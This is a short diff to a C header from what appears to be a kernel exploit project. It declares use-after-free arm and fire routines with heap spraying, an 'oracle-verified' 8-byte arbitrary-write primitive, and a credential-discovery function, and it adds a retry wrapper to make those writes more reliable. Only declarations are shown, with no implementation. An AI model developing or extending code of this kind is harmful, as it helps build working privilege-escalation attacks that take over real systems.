@@ -160,8 +160,14 @@ unsigned long long uaf_arm(unsigned long long target, int syn_zero, int spray_co
 /* Fire the pad report of an armed pair.  Only call with a confirmed arm. */
 int uaf_fire(void);
 void uaf_disarm(void);
+/* How many times a single store is attempted before it is reported failed.
+ * Each attempt is oracle-gated, so a retry is never a blind write. */
+#define STORE_ATTEMPTS 3
+
 /* One complete, oracle-verified 8-byte store. */
 int write_store(unsigned long long target, int syn_zero, int spray_count);
+int write_store_retry(unsigned long long target, int syn_zero, int spray,
+                      const char *what);
 
 /* cred.c */
 int discover_cred(int cpu, unsigned char *raw, size_t cap,
